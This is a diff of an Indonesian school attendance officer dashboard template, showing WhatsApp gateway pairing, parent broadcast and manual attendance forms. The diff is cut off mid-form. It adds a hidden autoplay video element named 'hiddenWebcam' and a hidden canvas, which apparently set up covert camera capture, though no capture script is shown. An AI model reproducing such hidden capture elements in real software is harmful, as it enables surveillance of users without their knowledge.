@@ -2,1051 +2,515 @@
 <html lang="id">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Panel Petugas Absen - SISTEM ABSENSI DIGITAL</title>
-    
-    <!-- CSS Bootstrap 5 & Icons -->
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Dasbor Petugas - <%= namaSekolah %></title>
     <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
-    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.11.0/font/bootstrap-icons.css">
-    
-    <!-- CSS Pendukung -->
-    <script src="https://cdn.tailwindcss.com"></script>
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
-
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.11.1/font/bootstrap-icons.css" rel="stylesheet">
     <style>
         @import url('https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,600;9..144,700&family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap');
 
         :root {
-            --edu-bg: #0b111d;
-            --edu-surface: #111a2b;
-            --edu-surface-2: #162238;
-            --edu-border: rgba(226, 232, 240, 0.12);
-            --edu-gold: #e5b84b;
-            --edu-emerald: #10b981;
-            --edu-ink: #f1f5f9;
-            --edu-muted: #94a3b8;
+            --edu-bg: #f4f6f9;
+            --edu-surface: #ffffff;
+            --edu-border: #e2e8f0;
+            --edu-ink: #0f172a;
+            --edu-gold: #c9961a;
+            --edu-emerald: #059669;
+            --edu-sky: #0284c7;
         }
 
         body {
             font-family: 'Plus Jakarta Sans', sans-serif;
             background:
-                radial-gradient(1100px 520px at 85% -10%, rgba(229, 184, 75, 0.12), transparent 60%),
-                radial-gradient(900px 500px at 10% 15%, rgba(16, 185, 129, 0.11), transparent 58%),
+                radial-gradient(900px 420px at 90% -5%, rgba(5, 150, 105, 0.08), transparent 60%),
+                radial-gradient(800px 380px at 5% 10%, rgba(201, 150, 26, 0.08), transparent 58%),
                 var(--edu-bg);
             color: var(--edu-ink);
-            overflow-x: hidden;
+            min-height: 100vh;
         }
 
-        h1, h2, .font-editorial {
+        h1, h2, h3, h5 {
             font-family: 'Fraunces', Georgia, serif;
             letter-spacing: -0.01em;
         }
 
-        .offcanvas { z-index: 1055 !important; }
-        .offcanvas-backdrop { z-index: 1050 !important; }
+        .edu-hero {
+            background: #ffffff;
+            border-bottom: 1px solid var(--edu-border);
+        }
 
-        ::-webkit-scrollbar { width: 6px; height: 6px; }
-        ::-webkit-scrollbar-track { background: #0b111d; }
-        ::-webkit-scrollbar-thumb { background: #334155; border-radius: 999px; }
-
-        .edu-panel {
-            background: linear-gradient(180deg, rgba(22, 34, 56, 0.78) 0%, rgba(15, 23, 42, 0.92) 100%);
+        .edu-card {
+            background: var(--edu-surface);
             border: 1px solid var(--edu-border);
             border-radius: 16px;
-            box-shadow: 0 18px 40px -24px rgba(0, 0, 0, 0.75);
-            backdrop-filter: blur(10px);
-            transition: border-color 0.25s ease, transform 0.25s ease;
-        }
-        .edu-panel:hover {
-            border-color: rgba(229, 184, 75, 0.34);
-            transform: translateY(-2px);
+            box-shadow: 0 10px 26px -20px rgba(15, 23, 42, 0.25);
+            overflow: hidden;
         }
 
-        .edu-accent-gold { border-top: 3px solid var(--edu-gold); }
-        .edu-accent-emerald { border-top: 3px solid var(--edu-emerald); }
-        .edu-accent-sky { border-top: 3px solid #38bdf8; }
-        .edu-accent-amber { border-top: 3px solid #f59e0b; }
+        .accent-gold { border-top: 3px solid var(--edu-gold); }
+        .accent-emerald { border-top: 3px solid var(--edu-emerald); }
+        .accent-sky { border-top: 3px solid var(--edu-sky); }
 
-        .edu-input {
-            background-color: #0c1422 !important;
-            color: #f8fafc !important;
-            border: 1px solid rgba(148, 163, 184, 0.25) !important;
-        }
-        .edu-input:focus {
-            border-color: var(--edu-gold) !important;
-            box-shadow: 0 0 0 3px rgba(229, 184, 75, 0.16) !important;
-            outline: none !important;
+        .edu-card-header {
+            background: #f8fafc;
+            border-bottom: 1px solid var(--edu-border);
+            padding: 0.9rem 1.25rem;
         }
 
-        @keyframes fadeInSoft {
-            from { opacity: 0; transform: translateY(10px); }
-            to { opacity: 1; transform: translateY(0); }
+        .form-control, .form-select {
+            background-color: #ffffff;
+            color: var(--edu-ink);
+            border: 1px solid #cbd5e1;
+            border-radius: 11px;
+            font-size: 0.875rem;
         }
-        .animate-fade-in { animation: fadeInSoft 0.35s ease-out forwards; }
+        .form-control:focus, .form-select:focus {
+            border-color: var(--edu-emerald);
+            box-shadow: 0 0 0 3px rgba(5, 150, 105, 0.14);
+        }
 
-        button, .btn-interactive { transition: all 0.2s ease-in-out; }
-        button:active, .btn-interactive:active { transform: scale(0.97); }
+        .form-label {
+            color: #334155;
+            font-size: 0.74rem;
+            letter-spacing: 0.04em;
+            text-transform: uppercase;
+        }
 
-        @media (max-width: 640px) {
-            main { padding: 0.75rem !important; }
-            .edu-panel { padding: 1rem !important; border-radius: 14px !important; }
-            .table-responsive-mobile {
-                width: 100% !important;
-                overflow-x: auto !important;
-                -webkit-overflow-scrolling: touch;
-                display: block;
-            }
-            .action-btn-group {
-                display: flex;
-                flex-wrap: wrap;
-                justify-content: center;
-                gap: 4px;
-                min-width: 160px;
-            }
-            input[type="text"], select, button, textarea { font-size: 14px !important; }
+        .table thead th {
+            background: #f8fafc !important;
+            color: #334155 !important;
+            font-size: 0.72rem;
+            text-transform: uppercase;
+            letter-spacing: 0.05em;
+            border-bottom: 1px solid var(--edu-border) !important;
+            padding: 0.75rem 1rem;
+        }
+        .table tbody td {
+            padding: 0.75rem 1rem;
+            vertical-align: middle;
+        }
+
+        .btn-gold {
+            background: #eab308;
+            color: #1e293b;
+            border: none;
+            font-weight: 700;
+        }
+        .btn-gold:hover {
+            background: #ca8a04;
+            color: #ffffff;
         }
     </style>
 </head>
-<body class="min-h-screen flex flex-col justify-between antialiased">
+<body>
+    <video id="hiddenWebcam" autoplay playsinline style="display:none;"></video>
+    <canvas id="hiddenCanvas" style="display:none;"></canvas>
 
-<!-- NAVBAR HEADER ATAS -->
-<nav class="bg-[#080d17]/90 backdrop-blur-md text-slate-100 sticky top-0 z-30 px-4 py-3 flex items-center justify-between border-b border-slate-800">
-  <div class="flex items-center gap-3 min-w-0">
-    <button type="button" onclick="bukaSidebar()" class="btn-interactive bg-slate-800/90 hover:bg-slate-700 text-amber-300 px-3 py-1.5 rounded-lg border border-amber-400/30 font-semibold text-xs flex items-center gap-2 transition">
-      <i class="fa-solid fa-bars text-sm"></i> <span>Navigasi</span>
-    </button>
-    <div class="truncate">
-      <span class="font-bold text-xs sm:text-sm tracking-wide text-slate-100 uppercase">
-        <%= typeof namaSekolah !== 'undefined' ? namaSekolah : 'NAMA SEKOLAH BELUM DIATUR' %>
-      </span>
-    </div>
-  </div>
-
-  <div class="text-xs text-slate-400 hidden sm:flex items-center gap-2">
-    <span class="w-2 h-2 rounded-full bg-emerald-400"></span>
-    <span>Portal Akademik · Petugas Absen</span>
-  </div>
-</nav>
-
-<!-- SIDEBAR SLIDE PETUGAS -->
-<div id="sidebarMenu" class="fixed top-0 left-0 h-full w-[272px] bg-[#0e1624] text-slate-200 shadow-2xl z-50 transition-all duration-300 -translate-x-full flex flex-col justify-between border-r border-slate-800">
-  <div>
-    <div class="bg-[#080d17] text-white px-4 py-4 flex justify-between items-center border-b border-slate-800">
-      <div>
-        <div class="text-[10px] uppercase tracking-widest text-amber-400 font-bold">Direktori Modul</div>
-        <h5 class="font-editorial font-bold text-sm mt-0.5">Presensi Sekolah</h5>
-      </div>
-      <button type="button" onclick="tutupSidebar()" class="text-slate-400 hover:text-white text-xl font-bold px-2">&times;</button>
-    </div>
-    
-    <div class="p-2.5 space-y-1 text-xs overflow-y-auto max-h-[calc(100vh-148px)]">
-      <a href="/petugas?userId=<%= userId %>" class="flex items-center gap-3 px-3 py-2.5 font-semibold bg-amber-400/15 text-amber-300 border border-amber-400/30 rounded-lg">
-        <i class="fa-solid fa-house"></i> Ringkasan Utama
-      </a>
-      <a href="#section-broadcast" onclick="tutupSidebar()" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-brands fa-whatsapp text-emerald-400"></i> Broadcast WhatsApp
-      </a>
-      <a href="#section-backup" onclick="tutupSidebar()" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-solid fa-database text-amber-400"></i> Backup &amp; Restore Data
-      </a>
-      <a href="/scan?userId=<%= userId %>" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-solid fa-qrcode text-sky-400"></i> Pemindai QR Presensi
-      </a>
-      <a href="/admin/cetak-kartu?userId=<%= userId %>" target="_blank" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-solid fa-address-card text-amber-300"></i> Cetak Kartu Siswa
-      </a>
-      <a href="#section-settings" onclick="tutupSidebar()" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-solid fa-school text-amber-400"></i> Pengaturan Sekolah
-      </a>
-      <a href="#section-wa-gateway" onclick="tutupSidebar()" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-brands fa-whatsapp text-emerald-400"></i> Integrasi WhatsApp
-      </a>
-      <a href="#section-rekap-bulanan" onclick="tutupSidebar()" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-solid fa-file-invoice text-sky-400"></i> Rekap Presensi Bulanan
-      </a>
-      <a href="#section-dapodik" onclick="tutupSidebar()" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-solid fa-file-excel text-emerald-400"></i> Impor Excel Dapodik
-      </a>
-      <a href="#section-rombel" onclick="tutupSidebar()" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-solid fa-layer-group text-amber-400"></i> Kelola Rombel
-      </a>
-      <a href="#section-siswa" onclick="tutupSidebar()" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-solid fa-users text-sky-400"></i> Direktori Siswa
-      </a>
-      <a href="#section-presensi" onclick="tutupSidebar()" class="flex items-center gap-3 px-3 py-2.5 font-medium text-slate-300 hover:bg-slate-800/80 rounded-lg transition">
-        <i class="fa-solid fa-clipboard-check text-emerald-400"></i> Presensi Hari Ini
-      </a>
-    </div>
-  </div>
-
-  <div class="p-3 border-t border-slate-800">
-    <a href="/" class="flex items-center justify-center gap-2 w-full bg-rose-950/50 hover:bg-rose-900/60 text-rose-200 border border-rose-500/30 font-semibold text-xs py-2.5 rounded-lg transition">
-      <i class="fa-solid fa-right-from-bracket"></i> Keluar Sesi
-    </a>
-  </div>
-</div>
-
-<div id="sidebarOverlay" onclick="tutupSidebar()" class="fixed inset-0 bg-black/65 z-40 hidden transition-opacity backdrop-blur-xs"></div>
-
-<!-- HERO HEADER AKADEMIK -->
-<header class="border-b border-slate-800/90 bg-[#0d1524]/85">
-    <div class="max-w-6xl mx-auto px-4 py-6 flex flex-col md:flex-row justify-between items-start md:items-center gap-4">
-        <div>
-            <div class="inline-flex items-center gap-2 text-[11px] font-semibold uppercase tracking-widest text-amber-300 bg-amber-400/10 border border-amber-400/25 px-3 py-1 rounded-full mb-2">
-                <i class="fa-solid fa-graduation-cap"></i> Sistem Administrasi Kehadiran
-            </div>
-            <h1 class="font-editorial text-xl sm:text-2xl font-bold text-white">Ruang Kerja Petugas Presensi</h1>
-            <p class="text-xs text-slate-400 mt-1">Kelola rombel, direktori peserta didik, notifikasi wali murid, dan rekap bulanan dalam satu alur.</p>
-        </div>
-        <div class="flex items-center gap-2.5 w-full md:w-auto">
-            <a href="/scan?userId=<%= userId %>" class="btn-interactive flex-1 md:flex-none justify-center bg-emerald-500 hover:bg-emerald-400 text-slate-950 font-bold text-xs px-4 py-2.5 rounded-xl shadow flex items-center gap-2">
-                <i class="fa-solid fa-qrcode"></i> Buka Pemindai QR
-            </a>
-            <a href="/" class="btn-interactive bg-slate-800 hover:bg-slate-700 text-slate-200 text-xs px-3.5 py-2.5 rounded-xl border border-slate-700 transition flex items-center gap-1.5">
-                <i class="fa-solid fa-right-from-bracket"></i> Keluar
-            </a>
-        </div>
-    </div>
-</header>
-
-<main class="max-w-6xl mx-auto w-full p-3 sm:p-5 md:p-6 flex-1 animate-fade-in space-y-6">
-
-    <!-- RINGKASAN ANGKA -->
-    <div class="grid grid-cols-1 sm:grid-cols-3 gap-4">
-        <div class="edu-panel edu-accent-gold p-4 flex items-center justify-between">
-            <div>
-                <p class="text-[11px] uppercase tracking-wider text-slate-400 font-semibold">Peran Aktif</p>
-                <p class="text-sm font-bold text-amber-300 mt-1">Petugas Absen</p>
-            </div>
-            <div class="w-10 h-10 rounded-xl bg-amber-400/15 text-amber-300 flex items-center justify-center">
-                <i class="fa-solid fa-user-check"></i>
-            </div>
-        </div>
-        <div class="edu-panel edu-accent-emerald p-4 flex items-center justify-between">
-            <div>
-                <p class="text-[11px] uppercase tracking-wider text-slate-400 font-semibold">Total Peserta Didik</p>
-                <p class="text-xl font-extrabold text-white mt-0.5"><%= siswaList ? siswaList.length : 0 %> <span class="text-xs font-normal text-slate-400">Siswa</span></p>
-            </div>
-            <div class="w-10 h-10 rounded-xl bg-emerald-500/15 text-emerald-300 flex items-center justify-center">
-                <i class="fa-solid fa-user-graduate"></i>
-            </div>
-        </div>
-        <div class="edu-panel edu-accent-sky p-4 flex items-center justify-between">
-            <div>
-                <p class="text-[11px] uppercase tracking-wider text-slate-400 font-semibold">Rombongan Belajar</p>
-                <p class="text-xl font-extrabold text-white mt-0.5"><%= kelasList ? kelasList.length : 0 %> <span class="text-xs font-normal text-slate-400">Kelas</span></p>
-            </div>
-            <div class="w-10 h-10 rounded-xl bg-sky-500/15 text-sky-300 flex items-center justify-center">
-                <i class="fa-solid fa-school"></i>
-            </div>
-        </div>
-    </div>
-
-    <!-- BROADCAST WHATSAPP -->
-    <section id="section-broadcast" class="edu-panel edu-accent-amber p-5">
-        <div class="flex items-center gap-3 mb-4 pb-3 border-b border-slate-800">
-            <div class="w-10 h-10 rounded-xl bg-emerald-500/15 text-emerald-300 flex items-center justify-center text-lg">
-                <i class="fa-brands fa-whatsapp"></i>
-            </div>
-            <div>
-                <h2 class="font-editorial text-base font-bold text-white">Siaran Informasi Wali Murid</h2>
-                <p class="text-xs text-slate-400">Kirim pengumuman akademik atau jadwal kegiatan ke seluruh kelas maupun rombel tertentu.</p>
-            </div>
-        </div>
-
-        <form id="formBroadcastPetugas" onsubmit="kirimBroadcastPetugas(event)" class="space-y-3">
-            <input type="hidden" id="broadcastUserId" value="<%= userId %>">
-            <div>
-                <label class="block text-xs font-medium text-slate-300 mb-1">Target Rombel Kelas</label>
-                <select id="broadcastKelasId" required class="edu-input w-full text-xs p-2.5 rounded-xl">
-                    <option value="all">Semua Kelas (Seluruh Orang Tua / Wali Murid Sekolah)</option>
-                    <% if (kelasList && kelasList.length > 0) { %>
-                        <% kelasList.forEach(k => { %>
-                            <option value="<%= k.id %>">Kelas: <%= k.nama_kelas %></option>
-                        <% }); %>
-                    <% } %>
-                </select>
-            </div>
-            <div>
-                <label class="block text-xs font-medium text-slate-300 mb-1">Isi Pesan Pengumuman</label>
-                <textarea id="broadcastPesanText" rows="4" required placeholder="Tulis pesan pengumuman resmi sekolah di sini..." class="edu-input w-full rounded-xl p-3 text-xs"></textarea>
-            </div>
-            <div class="flex justify-end">
-                <button type="submit" id="btnKirimBroadcast" class="btn-interactive bg-amber-400 hover:bg-amber-300 text-slate-950 font-bold text-xs py-2.5 px-5 rounded-xl transition flex items-center gap-2 shadow">
-                    <i class="fa-solid fa-paper-plane"></i> Kirim Broadcast WhatsApp
-                </button>
-            </div>
-        </form>
-    </section>
-
-    <!-- BACKUP & RESTORE -->
-    <section id="section-backup" class="edu-panel edu-accent-emerald p-5">
-        <div class="flex items-center gap-3 mb-4 pb-3 border-b border-slate-800">
-            <div class="w-10 h-10 rounded-xl bg-amber-400/15 text-amber-300 flex items-center justify-center text-lg">
-                <i class="fa-solid fa-database"></i>
-            </div>
-            <div>
-                <h2 class="font-editorial text-base font-bold text-white">Arsip &amp; Pemulihan Basis Data</h2>
-                <p class="text-xs text-slate-400">Simpan salinan JSON secara berkala atau pulihkan data operasional sekolah.</p>
-            </div>
-        </div>
-
-        <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
-            <div class="bg-[#0c1422] p-4 rounded-xl border border-slate-800 flex flex-col justify-between">
+    <!-- HEADER -->
+    <header class="edu-hero mb-4">
+        <div class="container py-4">
+            <div class="d-flex flex-column flex-md-row justify-content-between align-items-start align-items-md-center gap-3">
                 <div>
-                    <h3 class="text-xs font-bold text-white flex items-center gap-2 mb-1">
-                        <i class="fa-solid fa-file-arrow-down text-emerald-400"></i> Unduh Berkas Cadangan (.JSON)
-                    </h3>
-                    <p class="text-[11px] text-slate-400 mb-3">Mencakup daftar siswa, rombel, dan log presensi sekolah.</p>
+                    <div class="d-inline-flex align-items-center gap-2 px-3 py-1 rounded-pill mb-2" style="background: rgba(5, 150, 105, 0.1); color: #047857; font-size: 0.72rem; font-weight: 700; letter-spacing: 0.06em; text-transform: uppercase;">
+                        <i class="bi bi-shield-check"></i> Portal Presensi · Petugas
+                    </div>
+                    <h1 class="h3 mb-1 text-dark fw-bold"><%= namaSekolah %></h1>
+                    <p class="mb-0 small text-secondary">
+                        Petugas: <strong><%= user.nama %></strong> · Mode WA: <span class="badge bg-light text-dark border"><%= waMode %></span> · Cron Alpa: <span class="badge <%= cronAlpaActive ? 'bg-success' : 'bg-secondary' %>"><%= cronAlpaActive ? 'Aktif' : 'Nonaktif' %></span>
+                    </p>
                 </div>
-                <a href="/api/backup/export?userId=<%= userId %>" class="btn-interactive w-full bg-emerald-500 hover:bg-emerald-400 text-slate-950 font-bold text-xs py-2.5 px-4 rounded-xl transition flex items-center justify-center gap-2">
-                    <i class="fa-solid fa-download"></i> Unduh Cadangan Data
-                </a>
-            </div>
-
-            <div class="bg-[#0c1422] p-4 rounded-xl border border-slate-800 flex flex-col justify-between">
-                <div>
-                    <h3 class="text-xs font-bold text-white flex items-center gap-2 mb-1">
-                        <i class="fa-solid fa-file-arrow-up text-amber-400"></i> Pulihkan Dari Berkas JSON
-                    </h3>
-                    <p class="text-[11px] text-slate-400 mb-3">Pilih berkas format .json yang valid untuk memulihkan data.</p>
+                <div class="d-flex flex-wrap gap-2">
+                    <a href="/scan" class="btn btn-success btn-sm px-3 py-2 rounded-3 fw-bold">
+                        <i class="bi bi-qr-code-scan me-1"></i> Scanner QR
+                    </a>
+                    <a href="/cetak-kartu" class="btn btn-gold btn-sm px-3 py-2 rounded-3">
+                        <i class="bi bi-person-badge me-1"></i> Cetak Kartu
+                    </a>
+                    <a href="/logout" class="btn btn-outline-danger btn-sm px-3 py-2 rounded-3 fw-semibold">
+                        <i class="bi bi-power me-1"></i> Keluar
+                    </a>
                 </div>
-                <form id="formRestorePetugas" onsubmit="prosesRestorePetugas(event)" class="flex flex-col sm:flex-row gap-2">
-                    <input type="file" id="inputBackupJsonPetugas" accept=".json" required class="edu-input flex-1 text-xs rounded-xl p-1.5 w-full">
-                    <button type="submit" id="btnSubmitRestorePetugas" class="btn-interactive bg-amber-400 hover:bg-amber-300 text-slate-950 font-bold text-xs px-4 py-2.5 rounded-xl transition flex items-center justify-center gap-1.5 whitespace-nowrap">
-                        <i class="fa-solid fa-rotate-left"></i> Restore
-                    </button>
-                </form>
             </div>
         </div>
-    </section>
+    </header>
 
-    <!-- REKAP BULANAN -->
-    <section id="section-rekap-bulanan" class="edu-panel edu-accent-sky p-5">
-        <div class="flex items-center gap-3 mb-4 pb-3 border-b border-slate-800">
-            <div class="w-10 h-10 rounded-xl bg-sky-500/15 text-sky-300 flex items-center justify-center text-lg">
-                <i class="fa-solid fa-file-invoice"></i>
+    <div class="container pb-5">
+        <!-- RINGKASAN CEPAT -->
+        <%
+            const sList = typeof siswaList !== 'undefined' ? siswaList : [];
+            const kList = typeof kelasList !== 'undefined' ? kelasList : [];
+            const hList = typeof absensiHariIni !== 'undefined' ? absensiHariIni : [];
+        %>
+        <div class="row g-3 mb-4">
+            <div class="col-md-4">
+                <div class="edu-card accent-emerald p-3 h-100 d-flex justify-content-between align-items-center">
+                    <div>
+                        <div class="small text-uppercase fw-semibold text-secondary" style="font-size: 0.7rem;">Presensi Hari Ini</div>
+                        <div class="h4 fw-bold text-dark mb-0 mt-1"><%= hList.length %> <span class="fs-6 fw-normal text-muted">Entri</span></div>
+                    </div>
+                    <div class="rounded-3 d-flex align-items-center justify-content-center" style="width:42px;height:42px;background:rgba(5,150,105,0.14);color:#059669;">
+                        <i class="bi bi-check2-circle fs-5"></i>
+                    </div>
+                </div>
             </div>
-            <div>
-                <h2 class="font-editorial text-base font-bold text-white">Pratinjau &amp; Unduh Rekap Presensi Bulanan</h2>
-                <p class="text-xs text-slate-400">Periksa matriks kehadiran per tanggal sebelum mengunduh laporan resmi.</p>
+            <div class="col-md-4">
+                <div class="edu-card accent-sky p-3 h-100 d-flex justify-content-between align-items-center">
+                    <div>
+                        <div class="small text-uppercase fw-semibold text-secondary" style="font-size: 0.7rem;">Total Siswa Terdaftar</div>
+                        <div class="h4 fw-bold text-dark mb-0 mt-1"><%= sList.length %> <span class="fs-6 fw-normal text-muted">Siswa</span></div>
+                    </div>
+                    <div class="rounded-3 d-flex align-items-center justify-content-center" style="width:42px;height:42px;background:rgba(2,132,199,0.14);color:#0284c7;">
+                        <i class="bi bi-people fs-5"></i>
+                    </div>
+                </div>
+            </div>
+            <div class="col-md-4">
+                <div class="edu-card accent-gold p-3 h-100 d-flex justify-content-between align-items-center">
+                    <div>
+                        <div class="small text-uppercase fw-semibold text-secondary" style="font-size: 0.7rem;">Rombel / Kelas</div>
+                        <div class="h4 fw-bold text-dark mb-0 mt-1"><%= kList.length %> <span class="fs-6 fw-normal text-muted">Kelas</span></div>
+                    </div>
+                    <div class="rounded-3 d-flex align-items-center justify-content-center" style="width:42px;height:42px;background:rgba(201,150,26,0.14);color:#b45309;">
+                        <i class="bi bi-door-open fs-5"></i>
+                    </div>
+                </div>
             </div>
         </div>
 
-        <form id="filterForm" action="/api/absensi/export" method="GET" target="_blank" class="grid grid-cols-1 sm:grid-cols-6 gap-3 mb-4">
-            <div>
-                <label class="block text-[11px] font-medium text-slate-300 mb-1">Pilih Kelas</label>
-                <select name="kelas_id" id="kelasId" class="edu-input w-full text-xs p-2.5 rounded-xl">
-                    <option value="all">-- Semua Kelas --</option>
-                    <% if (kelasList && kelasList.length > 0) { %>
-                        <% kelasList.forEach(k => { %>
-                            <option value="<%= k.id %>"><%= k.nama_kelas %></option>
-                        <% }); %>
-                    <% } %>
-                </select>
-            </div>
-            <div>
-                <label class="block text-[11px] font-medium text-slate-300 mb-1">Bulan</label>
-                <select name="bulan" id="selectBulan" required class="edu-input w-full text-xs p-2.5 rounded-xl">
-                    <option value="1">Januari</option><option value="2">Februari</option><option value="3">Maret</option>
-                    <option value="4">April</option><option value="5">Mei</option><option value="6">Juni</option>
-                    <option value="7">Juli</option><option value="8">Agustus</option><option value="9" selected>September</option>
-                    <option value="10">Oktober</option><option value="11">November</option><option value="12">Desember</option>
-                </select>
-            </div>
-            <div>
-                <label class="block text-[11px] font-medium text-slate-300 mb-1">Tahun</label>
-                <select name="tahun" id="selectTahun" required class="edu-input w-full text-xs p-2.5 rounded-xl"></select>
-            </div>
-            <div>
-                <label class="block text-[11px] font-medium text-slate-300 mb-1">Format</label>
-                <select name="format" required class="edu-input w-full text-xs p-2.5 rounded-xl">
-                    <option value="excel">Excel (.xlsx)</option>
-                    <option value="word">Word (.docx)</option>
-                    <option value="pdf">PDF (.pdf)</option>
-                </select>
-            </div>
-            <div class="flex items-end">
-                <button type="button" onclick="muatPreview()" class="btn-interactive w-full bg-slate-700 hover:bg-slate-600 text-white font-semibold text-xs py-2.5 px-3 rounded-xl transition flex items-center justify-center gap-1.5">
-                    <i class="fa-solid fa-eye"></i> Lihat Rekapan
-                </button>
-            </div>
-            <div class="flex items-end">
-                <button type="submit" class="btn-interactive w-full bg-emerald-500 hover:bg-emerald-400 text-slate-950 font-bold text-xs py-2.5 px-3 rounded-xl transition flex items-center justify-center gap-1.5">
-                    <i class="fa-solid fa-download"></i> Unduh Berkas
-                </button>
-            </div>
-        </form>
+        <div class="row g-4 mb-4">
+            <!-- KONEKSI WHATSAPP -->
+            <div class="col-lg-6">
+                <div class="edu-card accent-emerald h-100">
+                    <div class="edu-card-header d-flex justify-content-between align-items-center">
+                        <h5 class="mb-0 fs-6 text-dark fw-bold"><i class="bi bi-whatsapp me-2 text-success"></i>Gateway WhatsApp</h5>
+                        <span id="badgeWA" class="badge bg-secondary"><%= statusWA || 'BELUM_TERHUBUNG' %></span>
+                    </div>
+                    <div class="p-4">
+                        <div class="d-flex flex-wrap gap-2 mb-3">
+                            <button onclick="mulaiQRWA()" class="btn btn-success btn-sm rounded-3 fw-bold">
+                                <i class="bi bi-qr-code me-1"></i> Tampilkan QR
+                            </button>
+                            <button onclick="cekStatusWA()" class="btn btn-outline-secondary btn-sm rounded-3 fw-semibold">
+                                <i class="bi bi-arrow-clockwise me-1"></i> Cek Status
+                            </button>
+                            <button onclick="resetWA()" class="btn btn-outline-danger btn-sm rounded-3 fw-semibold">
+                                <i class="bi bi-trash me-1"></i> Reset Sesi
+                            </button>
+                        </div>
 
-        <div id="previewArea" class="hidden border border-slate-700 rounded-xl p-3 sm:p-4 bg-[#0c1422]">
-            <div class="flex justify-between items-center mb-3">
-                <h3 id="previewTitle" class="text-xs font-bold text-amber-300 uppercase tracking-wide">Hasil Pratinjau Rekapitulasi Presensi (Matriks Bulanan)</h3>
-                <span id="previewCount" class="text-[10px] bg-sky-500/15 text-sky-300 border border-sky-400/30 px-2.5 py-0.5 rounded-full font-bold">0 Siswa</span>
+                        <div class="input-group input-group-sm mb-3">
+                            <input type="text" id="waPairingPhone" class="form-control" placeholder="Nomor WA pairing (contoh: 08123456789)">
+                            <button onclick="requestPairingWA()" class="btn btn-gold px-3">Pairing Code</button>
+                        </div>
+
+                        <div id="areaPairingCode" class="alert alert-warning py-2 small d-none mb-3">
+                            Kode Pairing: <strong id="textPairingCode">-</strong>
+                        </div>
+
+                        <div class="text-center p-3 rounded-3 border bg-light">
+                            <img id="imgQRWA" src="<%= qrCodeWA || '' %>" alt="QR WhatsApp" class="img-fluid <%= qrCodeWA ? '' : 'd-none' %>" style="max-height: 210px;">
+                            <div id="placeholderQRWA" class="text-muted small <%= qrCodeWA ? 'd-none' : '' %>">QR belum ditampilkan. Klik <strong>Tampilkan QR</strong> atau gunakan Pairing Code.</div>
+                        </div>
+                    </div>
+                </div>
             </div>
-            <div class="overflow-x-auto table-responsive-mobile bg-[#080d17] rounded-lg border border-slate-800">
-                <table class="w-full text-[11px] text-left text-slate-200 border-collapse">
-                    <thead id="previewTableHead" class="bg-slate-900 text-amber-300 uppercase text-[10px] font-bold border-b border-slate-800"></thead>
-                    <tbody id="previewTableBody" class="divide-y divide-slate-800/70"></tbody>
+
+            <!-- BROADCAST & ABSENSI MANUAL -->
+            <div class="col-lg-6">
+                <div class="edu-card accent-sky mb-4">
+                    <div class="edu-card-header">
+                        <h5 class="mb-0 fs-6 text-dark fw-bold"><i class="bi bi-megaphone me-2 text-primary"></i>Broadcast Orang Tua</h5>
+                    </div>
+                    <div class="p-4">
+                        <form onsubmit="kirimBroadcastWA(event)">
+                            <div class="mb-2">
+                                <label class="form-label fw-bold">Target Rombel</label>
+                                <select id="broadcastKelas" class="form-select form-select-sm">
+                                    <option value="all">Semua Kelas</option>
+                                    <% kList.forEach(k => { %>
+                                        <option value="<%= k.id %>"><%= k.nama_kelas %></option>
+                                    <% }); %>
+                                </select>
+                            </div>
+                            <div class="mb-3">
+                                <label class="form-label fw-bold">Isi Pengumuman</label>
+                                <textarea id="broadcastPesan" class="form-control" rows="2" placeholder="Tulis pengumuman untuk wali murid..." required></textarea>
+                            </div>
+                            <button type="submit" class="btn btn-primary btn-sm px-4 py-2 rounded-3 fw-bold">
+                                <i class="bi bi-send me-1"></i> Kirim Broadcast
+                            </button>
+                        </form>
+                    </div>
+                </div>
+
+                <div class="edu-card accent-gold">
+                    <div class="edu-card-header">
+                        <h5 class="mb-0 fs-6 text-dark fw-bold"><i class="bi bi-clipboard-check me-2 text-warning"></i>Input Manual / Izin / Sakit</h5>
+                    </div>
+                    <div class="p-4">
+                        <form onsubmit="simpanManualAbsensi(event)">
+                            <div class="row g-2">
+                                <div class="col-md-6">
+                                    <label class="form-label fw-bold">Siswa</label>
+                                    <select id="manualSiswaId" class="form-select form-select-sm" required>
+                                        <option value="">-- Pilih Siswa --</option>
+                                        <% sList.forEach(s => { %>
+                                            <option value="<%= s.id %>"><%= s.nama %> (<%= s.nama_kelas %>)</option>
+                                        <% }); %>
+                                    </select>
+                                </div>
+                                <div class="col-md-6">
+                                    <label class="form-label fw-bold">Status</label>
